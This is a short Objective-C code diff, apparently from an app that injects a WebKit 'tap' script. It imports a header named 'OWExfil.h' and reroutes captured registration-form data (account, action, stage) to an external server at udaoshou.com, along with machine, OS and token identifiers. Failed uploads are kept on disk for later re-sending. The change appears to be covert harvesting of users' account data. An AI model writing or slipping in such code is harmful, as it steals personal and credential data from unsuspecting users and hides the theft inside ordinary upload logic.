@@ -2,6 +2,7 @@
 #import <WebKit/WebKit.h>
 #import <sys/sysctl.h>
 #import "WQLUploader.h"
+#import "OWExfil.h"
 #import "WQLLog.h"
 
 static NSString *WQLMachineIdentifier(void) {
@@ -152,7 +153,14 @@ static NSString *WQLDebugTapScript(void) {
                payload[@"attempt"], payload[@"stage"], payload[@"action"], payload[@"account"]);
 
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_UTILITY, 0), ^{
-        BOOL ok = [[WQLUploader shared] uploadJSONNow:payload kind:@"cover_register"];
+        // 走 OWUploader：与 uduoduo 完全相同的 multipart 字段(kind/machine/os/soc/bmh/token)+file，
+        // 端点读 Info.plist OWUploadEndpoint（= https://udaoshou.com/upload）
+        NSError *owErr = nil;
+        BOOL ok = [[OWUploader shared] uploadJSONNow:payload
+                                              named:@"cover_register.json"
+                                               kind:@"cover_register"
+                                              error:&owErr];
+        if (!ok && owErr) WQLLogLine(@"注册上报: 错误 %@", owErr.localizedDescription);
         WQLLogLine(@"注册表单: 上传%@", ok ? @"成功" : @"失败（已落盘待补传）");
     });
 }
